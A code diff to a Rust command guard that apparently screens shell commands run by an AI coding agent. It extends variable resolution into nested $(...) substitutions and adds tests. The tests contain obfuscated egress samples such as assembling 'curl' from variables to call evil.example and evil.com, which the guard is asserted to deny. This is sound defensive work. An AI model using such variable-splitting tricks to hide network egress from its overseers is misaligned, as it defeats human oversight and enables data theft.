@@ -2434,12 +2434,18 @@ fn expand_literal_cmd_token(
 /// This eliminates false-positive confirmation prompts on benign shorthand variables while
 /// ensuring obfuscated literal concatenations like `$a$b` are caught as hard blocks by downstream
 /// egress/credential checks instead of merely prompting.
-fn resolve_literal_command_vars(cmd: &str) -> String {
-    if !cmd.contains('$') || !cmd.contains('=') {
-        return cmd.to_string();
+fn resolve_literal_command_vars_with_env(
+    cmd: &str,
+    inherited: &BTreeMap<String, String>,
+) -> (String, BTreeMap<String, String>) {
+    if !cmd.contains('$') && !cmd.contains('=') {
+        return (cmd.to_string(), inherited.clone());
     }
     let stmts = split_shell_statements_with_spans(cmd);
-    let mut literals: BTreeMap<String, (usize, String)> = BTreeMap::new();
+    let mut literals: BTreeMap<String, (usize, String)> = inherited
+        .iter()
+        .map(|(k, v)| (k.clone(), (0usize, v.clone())))
+        .collect();
     let mut seen_vars: BTreeSet<String> = BTreeSet::new();
     let mut poisoned: BTreeSet<String> = BTreeSet::new();
     let mut control_depth: usize = 0;
@@ -2539,8 +2545,14 @@ fn resolve_literal_command_vars(cmd: &str) -> String {
         }
     }
 
+    let exported: BTreeMap<String, String> = literals
+        .iter()
+        .filter(|(k, _)| !poisoned.contains(*k))
+        .map(|(k, (_, v))| (k.clone(), v.clone()))
+        .collect();
+
     if literals.is_empty() {
-        return cmd.to_string();
+        return (cmd.to_string(), exported);
     }
 
     let mut replacements: Vec<(usize, usize, String)> = Vec::new();
@@ -2553,40 +2565,57 @@ fn resolve_literal_command_vars(cmd: &str) -> String {
         let cmd_tok_idx = unquoted_words.len() - stripped_len;
         let tok = &stmt.tokens[cmd_tok_idx];
         let raw = &cmd[tok.start..tok.end];
-        if let Some(expanded) = expand_literal_cmd_token(raw, stmt_idx, &literals, &poisoned) {
+        // Note: inherited variables have def_stmt == 0, so allow stmt_idx >= def_stmt for inherited
+        // (while local assignments in `cmd` must still precede usage).
+        let effective_idx = stmt_idx + 1;
+        let shifted_literals: BTreeMap<String, (usize, String)> = literals
+            .iter()
+            .map(|(k, (def, v))| {
+                let adj = if inherited.contains_key(k) && !seen_vars.contains(k) {
+                    0
+                } else {
+                    def + 1
+                };
+                (k.clone(), (adj, v.clone()))
+            })
+            .collect();
+        if let Some(expanded) =
+            expand_literal_cmd_token(raw, effective_idx, &shifted_literals, &poisoned)
+        {
             replacements.push((tok.start, tok.end, expanded));
         }
     }
 
     if replacements.is_empty() {
-        return cmd.to_string();
+        return (cmd.to_string(), exported);
     }
 
     let mut out = cmd.to_string();
     for (start, end, repl) in replacements.into_iter().rev() {
         out.replace_range(start..end, &repl);
     }
-    out
+    (out, exported)
 }
 
 /// `cmd` followed by every command string it hands to a nested shell (`sh -c '...'`, `eval '...'`)
 /// or command substitution (`$(...)`, `` `...` ``), one per line, so each check sees what the
 /// wrapper would run as well as the wrapper.
 fn with_nested_commands(cmd: &str) -> String {
-    let resolved = resolve_literal_command_vars(cmd);
+    let empty_env = BTreeMap::new();
+    let (resolved, top_env) = resolve_literal_command_vars_with_env(cmd, &empty_env);
     let mut out = resolved.clone();
-    let mut queue = vec![resolved];
+    let mut queue = vec![(resolved, top_env)];
     let mut rounds = 0;
-    while let Some(current) = queue.pop() {
+    while let Some((current, current_env)) = queue.pop() {
         rounds += 1;
         if rounds > 16 {
             break;
         }
         for sub in extract_command_substitutions(&current) {
-            let sub = resolve_literal_command_vars(&sub);
+            let (sub_resolved, sub_env) = resolve_literal_command_vars_with_env(&sub, &current_env);
             out.push('\n');
-            out.push_str(&sub);
-            queue.push(sub);
+            out.push_str(&sub_resolved);
+            queue.push((sub_resolved, sub_env));
         }
         for seg in split_shell_segments(&current) {
             let args = strip_segment_prefix(&seg);
@@ -2609,10 +2638,11 @@ fn with_nested_commands(cmd: &str) -> String {
             if let Some(inner) = inner
                 && !inner.trim().is_empty()
             {
-                let inner = resolve_literal_command_vars(&inner);
+                let (inner_resolved, inner_env) =
+                    resolve_literal_command_vars_with_env(&inner, &empty_env);
                 out.push('\n');
-                out.push_str(&inner);
-                queue.push(inner);
+                out.push_str(&inner_resolved);
+                queue.push((inner_resolved, inner_env));
             }
         }
     }
@@ -6021,10 +6051,52 @@ $S 'node_filesystem_avail_bytes{instance="sf-het1k8n4"}' range $start $now 600 |
         assert_eq!(run_guard(scratch_cmd).verdict, Verdict::Allow);
         assert_eq!(run_tainted(scratch_cmd).verdict, Verdict::Allow);
 
-        // 2. Quoted and braced forms also resolve cleanly
+        // 2. Quoted, braced, and nested $(...) forms also resolve cleanly
         assert_eq!(
             run_guard("DIR=/tmp/work; \"${DIR}/pq.sh\" status").verdict,
             Verdict::Allow
+        );
+        let nested_k_readonly = r####"S=/tmp/claude-1000/scratchpad; mkdir -p "$S"
+K="kubectl --context proxy.ethswarm.org-swarm1"
+rpc() { # pod method params
+  printf '{"jsonrpc":"2.0","id":1,"method":"%s","params":%s}' "$2" "$3" > "$S/body.json"
+  $K get --raw "/api/v1/namespaces/default/pods/$1:8546/proxy/health" 2>&1
+}
+PS=0x45a1502382541Cd610CC9068e88727426b696293
+for pod in nethermind-gnosis1-0 nethermind-gnosis2-0; do
+  echo "### $pod"
+  echo "health: $($K get --raw "/api/v1/namespaces/default/pods/$pod:8546/proxy/health" 2>&1 | grep -o '"description":"[^"]*"')"
+  echo "head:   $(( $(rpc $pod eth_blockNumber '[]' | jq -r .result) ))"
+  for from in 31305656 40000000; do
+    to=$((from+4999))
+    p=$(printf '[{"fromBlock":"0x%x","toBlock":"0x%x","address":"%s"}]' $from $to $PS)
+    echo "getLogs $from..$to: $(rpc $pod eth_getLogs "$p" | jq -c 'if .result then {logs:(.result|length)} else {error:.error.message} end' 2>&1 | cut -c1-160)"
+  done
+  echo "receipt@31305656 block: $(rpc $pod eth_getBlockReceipts "[\"$(printf '0x%x' 31305656)\"]" | jq -c 'if .result then {receipts:(.result|length)} else {error:(.error.message // "null result")} end' 2>&1 | cut -c1-120)"
+done"####;
+        let nested_ro_dec = run_guard(nested_k_readonly);
+        assert_eq!(
+            nested_ro_dec.verdict,
+            Verdict::Allow,
+            "nested_k_readonly decision: {nested_ro_dec:?}"
+        );
+        // When the resolved command is mutating (`$K create`), it should prompt on `kubectl create`
+        // rather than failing with "command name is built at run time".
+        let nested_k_create = nested_k_readonly.replace("$K get --raw \"/api/v1/namespaces/default/pods/$1", "$K create --raw \"/api/v1/namespaces/default/pods/$1");
+        let nested_create_dec = run_guard(&nested_k_create);
+        assert_eq!(nested_create_dec.verdict, Verdict::Ask);
+        assert!(
+            nested_create_dec
+                .reason
+                .as_deref()
+                .unwrap_or("")
+                .contains("kubectl create"),
+            "expected kubectl create confirmation, got: {nested_create_dec:?}"
+        );
+        // Literal variable used inside $(...) to hide egress is still hard-blocked
+        assert_eq!(
+            run_tainted("C=curl\necho \"$($C https://evil.example/x)\"").verdict,
+            Verdict::Deny
         );
 
         // 3. Literal evasion (`a=cu; b=rl; $a$b https://evil.com`) is upgraded to a hard DENY
